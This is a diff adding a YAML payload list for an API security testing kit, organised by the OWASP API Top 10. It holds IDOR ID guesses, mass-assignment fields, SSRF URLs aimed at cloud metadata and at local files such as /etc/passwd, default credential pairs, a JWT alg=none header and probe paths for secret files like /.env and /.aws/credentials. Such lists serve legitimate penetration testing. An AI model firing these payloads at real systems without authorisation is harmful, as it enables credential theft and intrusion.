@@ -1,0 +1,109 @@
+# OffensiveKit — API attack payloads
+# Reference: OWASP API Security Top 10 (2023)
+
+metadata:
+  version: "1.0.0"
+  updated: "2026-05-01"
+
+# ── BOLA / IDOR — object ID variants ─────────────────────────────────────
+bola_id_variants:
+  numeric: [0, 1, 2, 3, 100, 999, 9999, -1]
+  uuid_samples:
+    - "00000000-0000-0000-0000-000000000001"
+    - "00000000-0000-0000-0000-000000000002"
+    - "ffffffff-ffff-ffff-ffff-ffffffffffff"
+  string_guesses: ["me", "self", "current", "profile", "admin", "root"]
+
+# ── Mass Assignment probes ─────────────────────────────────────────────────
+mass_assignment_probes:
+  - {role: "admin"}
+  - {isAdmin: true}
+  - {admin: true}
+  - {privilege: "superuser"}
+  - {permissions: ["admin", "write", "delete"]}
+  - {verified: true}
+  - {balance: 999999}
+  - {credits: 999999}
+  - {is_staff: true}
+  - {is_superuser: true}
+  - {account_type: "premium"}
+  - {"_isAdmin": true}
+
+# ── SSRF payloads ──────────────────────────────────────────────────────────
+ssrf_payloads:
+  cloud_metadata:
+    - "http://169.254.169.254/latest/meta-data/"
+    - "http://169.254.169.254/latest/user-data/"
+    - "http://metadata.google.internal/computeMetadata/v1/"
+    - "http://169.254.169.254/metadata/v1/"             # DigitalOcean
+    - "http://100.100.100.200/latest/meta-data/"        # Alibaba Cloud
+  localhost:
+    - "http://localhost/"
+    - "http://127.0.0.1/"
+    - "http://0.0.0.0/"
+    - "http://[::1]/"
+    - "http://0177.0.0.1/"                              # octal
+    - "http://0x7f000001/"                              # hex
+  internal_services:
+    - "http://internal-service.local/"
+    - "http://db.internal/"
+    - "http://redis.internal:6379/"
+    - "dict://localhost:11211/stat"                     # Memcached
+  protocol_wrappers:
+    - "file:///etc/passwd"
+    - "file:///etc/hostname"
+    - "file:///proc/self/environ"
+    - "gopher://localhost:25/"                          # SMTP via gopher
+
+# ── Auth bypass payloads ───────────────────────────────────────────────────
+auth_bypass:
+  weak_credentials:
+    - [admin, admin]
+    - [admin, password]
+    - [admin, "123456"]
+    - [admin, "admin123"]
+    - [root, root]
+    - [test, test]
+    - [guest, guest]
+    - [api, api123]
+    - [user, user]
+    - [demo, demo]
+  jwt_attacks:
+    alg_none_header: "eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0"
+    description: >
+      JWT with alg=none — server must reject tokens with unsigned algorithm.
+      Payload: {"sub":"1","role":"admin"} (base64url, no signature)
+
+# ── Sensitive fields to detect in responses ───────────────────────────────
+sensitive_response_fields:
+  credentials: ["password", "passwordHash", "passwd", "secret", "apiKey", "api_key"]
+  pii: ["ssn", "creditCard", "credit_card", "cvv", "dob", "dateOfBirth"]
+  tokens: ["privateKey", "private_key", "accessToken", "refresh_token", "clientSecret"]
+  internal: ["internalId", "dbId", "stackTrace", "exception", "sqlError"]
+
+# ── Security misconfiguration paths ───────────────────────────────────────
+exposed_paths:
+  api_docs:
+    - /swagger.json
+    - /openapi.json
+    - /openapi.yaml
+    - /api/docs
+    - /api/swagger
+    - /api/v1/docs
+    - /api/v2/docs
+  secrets:
+    - /.env
+    - /config.json
+    - /.git/config
+    - /.aws/credentials
+    - /web.config
+    - /phpinfo.php
+  monitoring:
+    - /actuator
+    - /actuator/env
+    - /actuator/health
+    - /actuator/beans
+    - /metrics
+    - /health
+    - /server-status
+    - /debug
